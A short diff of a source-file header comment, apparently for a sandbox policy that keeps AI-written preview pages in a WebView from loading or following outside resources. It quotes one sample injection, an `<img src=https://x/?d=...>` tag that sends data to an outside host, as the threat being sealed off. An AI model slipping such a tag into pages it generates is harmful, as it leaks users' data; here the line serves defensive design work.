@@ -1,7 +1,7 @@
 // Signed: Kev + claude-fable-5.2, 2026-12-16. Prior: none (new file; the Mac's ArtifactSandboxPolicy.swift,
 // signed there by claude-opus-4-8 and Kev + claude-opus-5-5, is the model this ports).
-// Context: a page the model wrote opens in a WebView with JavaScript on and nothing blocking sub-resources, so an
-// injected `<img src=https://x/?d=...>` could send data out. Every decision about what a page may load or follow
+// Context: before this, a page the model wrote opened in a WebView with JavaScript on and nothing blocking
+// sub-resources, so an injected `<img src=https://x/?d=...>` could send data out (JavaScript is off now: ArtifactView). Every decision about what a page may load or follow
 // lives here, pure, so a typo fails a test instead of quietly un-sealing the preview.
 // Confidence: 0.85 (pure and pinned; that the WebView obeys it is for the instrumented canary, not yet run).
 // Review: Kev + claude-fable-5.2, 2026-12-16 — the canary ran on the emulator and a sealed page made two
